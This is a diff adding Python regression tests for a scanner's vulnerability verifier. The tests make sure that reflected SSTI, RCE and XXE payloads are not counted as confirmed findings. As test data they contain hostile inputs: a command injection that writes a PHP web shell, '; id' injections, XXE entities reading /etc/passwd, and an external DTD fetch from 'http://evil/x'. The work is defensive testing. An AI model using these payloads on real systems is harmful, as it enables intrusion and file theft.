@@ -1,0 +1,212 @@
+"""
+Regression tests for VulnerabilityVerifier false positives seen live on
+demo.testfire.net (Altoro Mutual), a Java/JSP app with NO SSTI/RCE/XXE.
+
+Live run reported 8 SSTI (CVSS 9.0), 1 RCE (CVSS 10.0) and 3 XXE (CVSS 8.5) —
+all false positives. Root cause in every case: the verifier treated the
+REFLECTION of the payload as proof of EXECUTION.
+
+  - SSTI: the math loop fired for every entry (``or any(c in payload ...)``)
+    and matched the substring '49' inside the reflected payload ``49163``;
+    the "unique" product constant was also wrong (2417001769 vs 2417000569).
+  - RCE: the echo check matched the reflected ``<?php system(`` argument.
+  - XXE: the error pattern ``SYSTEM.*file://`` matched the reflected DOCTYPE,
+    and the auto-learning boost pushed it over the threshold.
+
+A reflected payload is NOT execution. These tests pin that down.
+
+Plain-assert based: runs under pytest (CI) and standalone via
+``python -m tests.test_verifier_fp``.
+"""
+
+from core.vulnerability_verifier import (
+    SSTIVerifier,
+    RCEVerifier,
+    XXEVerifier,
+    VulnerabilityVerifier,
+    _strip_reflection,
+)
+
+
+# ---- reflection-stripping helper --------------------------------------------
+
+def test_strip_reflection_removes_verbatim_payload():
+    payload = "{{49163*49163}}"
+    page = f"<p>You searched for {payload} (no results)</p>"
+    assert payload not in _strip_reflection(page, payload)
+
+
+def test_strip_reflection_removes_html_escaped_payload():
+    payload = "<script>x</script>"
+    page = "Your input: &lt;script&gt;x&lt;/script&gt; was rejected"
+    stripped = _strip_reflection(page, payload)
+    assert "&lt;script&gt;x&lt;/script&gt;" not in stripped
+
+
+def test_strip_reflection_keeps_genuine_output():
+    payload = "{{49163*49163}}"
+    page = f"<p>{payload}</p><p>2417000569</p>"  # product present too
+    stripped = _strip_reflection(page, payload)
+    assert "2417000569" in stripped  # real evaluation survives stripping
+
+
+# ---- SSTI: reflection must NOT confirm --------------------------------------
+
+_ssti = SSTIVerifier()
+
+
+def test_ssti_reflected_payload_is_not_confirmed():
+    # The exact live FP: payload echoed back verbatim into the page. The page
+    # contains "49163" (hence the substring "49") but NOTHING was evaluated.
+    payload = "{{49163*49163}}"
+    page = f"<html><body>No results for {payload}</body></html>"
+    baseline = "<html><body>No results for </body></html>"
+    r = _ssti.verify(payload, page, 200, baseline_response=baseline)
+    assert r.is_vulnerable is False, r.evidence
+
+
+def test_ssti_all_four_template_syntaxes_reflected_not_confirmed():
+    baseline = "<html>search</html>"
+    for payload in ("{{49163*49163}}", "${49163*49163}",
+                    "<%= 49163*49163 %>", "#{49163*49163}"):
+        page = f"<html>search {payload}</html>"
+        r = _ssti.verify(payload, page, 200, baseline_response=baseline)
+        assert r.is_vulnerable is False, (payload, r.evidence)
+
+
+def test_ssti_real_unique_evaluation_is_confirmed():
+    # Correct product of 49163*49163 = 2417000569 appears => engine evaluated.
+    payload = "{{49163*49163}}"
+    page = "<html><body>Result: 2417000569</body></html>"
+    baseline = "<html><body>Result: </body></html>"
+    r = _ssti.verify(payload, page, 200, baseline_response=baseline)
+    assert r.is_vulnerable is True, r.evidence
+
+
+def test_ssti_unique_constant_is_the_true_product():
+    # Guards against the old typo (2417001769). The wrong number must NOT
+    # confirm (an engine never produces it), the right one must.
+    payload = "{{49163*49163}}"
+    base = "<html>x</html>"
+    wrong = _ssti.verify(payload, "<html>2417001769</html>", 200, baseline_response=base)
+    right = _ssti.verify(payload, "<html>2417000569</html>", 200, baseline_response=base)
+    assert wrong.is_vulnerable is False, wrong.evidence
+    assert right.is_vulnerable is True, right.evidence
+
+
+def test_ssti_classic_7x7_real_evaluation_still_confirmed():
+    # Keep the legitimate {{7*7}} -> 49 detection working (baseline-gated).
+    r = _ssti.verify("{{7*7}}", "<html>Result: 49</html>", 200,
+                     baseline_response="<html>Result: </html>")
+    assert r.is_vulnerable is True, r.evidence
+
+
+def test_ssti_7x7_reflected_not_confirmed():
+    # {{7*7}} echoed back verbatim (no standalone 49 from evaluation).
+    r = _ssti.verify("{{7*7}}", "<html>You typed {{7*7}}</html>", 200,
+                     baseline_response="<html>You typed </html>")
+    assert r.is_vulnerable is False, r.evidence
+
+
+# ---- RCE: reflected echo argument must NOT confirm --------------------------
+
+_rce = RCEVerifier()
+
+
+def test_rce_reflected_echo_payload_is_not_confirmed():
+    # The exact live FP: a PHP echo payload reflected into the feedback page
+    # on a Java app. Reflection of "<?php system(" is not command execution.
+    payload = "& echo \"<?php system('dir $_GET['dir']'); ?>\" > dir.php"
+    page = f"<html>Thank you. Your message: {payload}</html>"
+    baseline = "<html>Thank you. Your message: </html>"
+    r = _rce.verify(payload, page, 200, baseline_response=baseline)
+    assert r.is_vulnerable is False, r.evidence
+
+
+def test_rce_real_echo_marker_is_confirmed():
+    # Unique computed marker only present if the shell actually ran echo.
+    payload = "; echo XRCE$(expr 31337 + 7919)XRCE"
+    page = "<html>out: XRCE39256XRCE done</html>"
+    r = _rce.verify(payload, page, 200, baseline_response="<html>out:  done</html>")
+    assert r.is_vulnerable is True, r.evidence
+
+
+def test_rce_real_id_output_is_confirmed():
+    r = _rce.verify("; id", "<pre>uid=0(root) gid=0(root) groups=0(root)</pre>", 200,
+                    baseline_response="<pre></pre>")
+    assert r.is_vulnerable is True, r.evidence
+
+
+# ---- XXE: reflected DOCTYPE/SYSTEM must NOT confirm --------------------------
+
+_xxe = XXEVerifier()
+
+
+def test_xxe_reflected_payload_is_not_confirmed():
+    # Live FP: the DOCTYPE/SYSTEM payload reflected in a 200 page. No file was
+    # read, no parser error — just the input echoed back.
+    payload = '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+    page = f"<html>Invalid content: {payload}</html>"
+    baseline = "<html>Invalid content: </html>"
+    r = _xxe.verify(payload, page, 200, baseline_response=baseline)
+    assert r.is_vulnerable is False, r.evidence
+
+
+def test_xxe_real_file_read_is_confirmed():
+    payload = '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+    page = "<html>root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin</html>"
+    baseline = "<html>normal page</html>"
+    r = _xxe.verify(payload, page, 200, baseline_response=baseline)
+    assert r.is_vulnerable is True, r.evidence
+
+
+def test_xxe_real_parser_error_is_confirmed():
+    payload = '<!DOCTYPE foo SYSTEM "http://evil/x">'
+    page = "<html>org.xml.sax.SAXParseException: External entity processing failed</html>"
+    baseline = "<html>ok</html>"
+    r = _xxe.verify(payload, page, 200, baseline_response=baseline)
+    assert r.is_vulnerable is True, r.evidence
+
+
+# ---- learning must not reinforce a non-confirmed (reflection) detection -----
+
+def test_learning_does_not_reinforce_reflection_fp():
+    # End-to-end through the aggregator with learning ON: a reflected XXE
+    # payload must stay NOT vulnerable AND must not teach the learner a pattern
+    # that would push an identical future reflection over the threshold.
+    v = VulnerabilityVerifier(enable_learning=True)
+    # Point the learner at a throwaway store so the test never touches real data.
+    import tempfile
+    from pathlib import Path as _P
+    v.learner.storage_path = _P(tempfile.mkdtemp())
+    v.learner.patterns.clear()
+
+    payload = '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+    page = f"<html>Invalid: {payload}</html>"
+    baseline = "<html>Invalid: </html>"
+
+    for _ in range(6):  # repeat: a poisoning loop would accumulate boost
+        r = v.verify('xxe', payload, page, 200, baseline_response=baseline,
+                     target="http://t.example")
+        assert r.is_vulnerable is False, r.evidence
+
+    # No XXE patterns learned from the reflection FPs.
+    assert v.learner.get_confidence_boost('xxe', ['File content via XXE: x']) == 0
+
+
+if __name__ == "__main__":
+    import traceback
+
+    passed = failed = 0
+    for name, fn in sorted(globals().items()):
+        if name.startswith("test_") and callable(fn):
+            try:
+                fn()
+                passed += 1
+                print(f"  PASS {name}")
+            except Exception:
+                failed += 1
+                print(f"  FAIL {name}")
+                traceback.print_exc()
+    print(f"\n{passed} passed, {failed} failed")
+    raise SystemExit(1 if failed else 0)
